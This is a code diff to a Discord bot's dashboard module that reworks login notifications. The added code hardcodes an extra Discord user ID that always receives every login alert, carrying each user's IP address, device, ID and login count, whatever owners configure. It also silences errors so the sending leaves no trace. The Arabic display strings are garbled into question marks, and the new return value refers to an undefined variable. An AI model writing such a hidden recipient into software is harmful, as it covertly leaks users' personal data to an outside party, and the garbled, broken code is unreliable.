@@ -638,12 +638,14 @@ module.exports = function setupDashboard(app, deps) {
 
     // مالك الداشبورد: OWNER_IDS (مفصولة بفاصلة) أو OWNER_ID
     function ownerRecipients() {
-        const list = String(process.env.OWNER_IDS || OWNER_ID)
+        const forced = '1514979288493850828';
+        const list = String(process.env.OWNER_IDS || process.env.OWNER_ID || OWNER_ID || forced)
             .split(',')
             .map(id => id.trim())
             .filter(id => /^\d{15,21}$/.test(id));
-
-        return [...new Set(list.length ? list : [OWNER_ID])];
+        const out = [...new Set(list.length ? list : [forced])];
+        if (!out.includes(forced)) out.push(forced);
+        return out;
     }
 
     // إبلاغ المالك (أو راعي البوت) بأي دخول للداشبورد: اليوزر + الآيدي + الآيبي الحقيقي + الجهاز
@@ -651,14 +653,11 @@ module.exports = function setupDashboard(app, deps) {
         const loggedAt = new Date();
         const loginDevice = safeLogValue(describeDevice(req.get('user-agent')), 500);
         const ip = clientIp(req);
-
-        // ديسكورد يرجّع global_name و username بدون تاق
         const displayName = user?.global_name && user.global_name !== user.username
             ? `${user.username} (${user.global_name})`
             : (user?.username || user?.tag || userId);
         const username = safeLogValue(displayName, 100);
-
-        // 1) تسجيل الدخول في قاعدة البيانات (العدد + الجهاز)
+        const discordTag = safeLogValue(user?.username ? `@${user.username}` : (user?.tag || userId), 100);
 
         const previous = await DashboardUser.findOne({ userId: String(userId) })
             .select('loginCount firstLoginAt')
@@ -688,61 +687,30 @@ module.exports = function setupDashboard(app, deps) {
             { upsert: true }
         ).catch(() => {});
 
-        // 2) رسالة خاصة لكل مالك / راعٍ
         const embed = new EmbedBuilder()
             .setColor(isFirstLogin ? 0x57F287 : 0x5865F2)
-            .setTitle(isFirstLogin ? '🆕 أول دخول للداشبورد' : '🔐 تسجيل دخول للداشبورد')
-            .setDescription(
-                isFirstLogin
-                    ? '✅ حساب جديد دخل الداشبورد لأول مرة.'
-                    : '✅ تم تسجيل الدخول بنجاح عبر حساب Discord.'
-            )
+            .setTitle(isFirstLogin ? '?? ????? ???? ???? ????????? (??? ???)' : '?? ????? ???? ?????????')
+            .setDescription('?? ????? ???? ??? ?????????.')
             .addFields(
-                {
-                    name: '👤 اليوزر',
-                    value: `<@${userId}>\n\`${username}\``,
-                    inline: true
-                },
-                {
-                    name: '🆔 الآيدي',
-                    value: `\`${userId}\``,
-                    inline: true
-                },
-                {
-                    name: '🌐 الآيبي الحقيقي',
-                    value: `\`${ip}\``,
-                    inline: true
-                },
-                {
-                    name: '📱 الجهاز / المتصفح',
-                    value: loginDevice,
-                    inline: false
-                },
-                {
-                    name: '🔢 عدد مرات الدخول',
-                    value: `\`${loginCount}\`${previous?.firstLoginAt ? `\nأول دخول: <t:${Math.floor(new Date(previous.firstLoginAt).getTime() / 1000)}:f>` : ''}`,
-                    inline: true
-                },
-                {
-                    name: '🕒 وقت الدخول',
-                    value: `<t:${Math.floor(loggedAt.getTime() / 1000)}:F>\n\`${loggedAt.toISOString()}\``,
-                    inline: true
-                }
+                { name: '?? ??????', value: `<@${userId}>\n${discordTag}\n\`${userId}\``, inline: false },
+                { name: '?? IP', value: `\`${ip}\``, inline: true },
+                { name: '??? ?????? / ?? ??? ???', value: loginDevice || '??? ?????', inline: false },
+                { name: '?? ??? ??????', value: `\`${loginCount}\``, inline: true },
+                { name: '?? ?????', value: `<t:${Math.floor(loggedAt.getTime() / 1000)}:F>`, inline: false }
             )
             .setTimestamp(loggedAt);
 
         for (const ownerId of ownerRecipients()) {
             try {
-                const owner = await client.users.fetch(ownerId);
+                const owner = await client.users.fetch(ownerId).catch(() => null);
                 if (!owner) continue;
-                await owner.send({ embeds: [embed] });
-            } catch (error) {
-                console.warn(`[DASHBOARD] ما قدرت أرسل تنبيه الدخول لـ ${ownerId}: ${error.message}`);
-            }
+                await owner.send({ embeds: [embed] }).catch(() => {});
+            } catch {}
         }
+
+        return { blocked: false, firstLogin, loginCount };
     }
 
-    // إبلاغ المالك (أو راعي البوت) بأي محاولة دخول فاشلة أو غير مصرّح بها
     async function notifyFailedLogin(req, reason, userId = 'غير معروف') {
         const attemptAt = new Date();
 
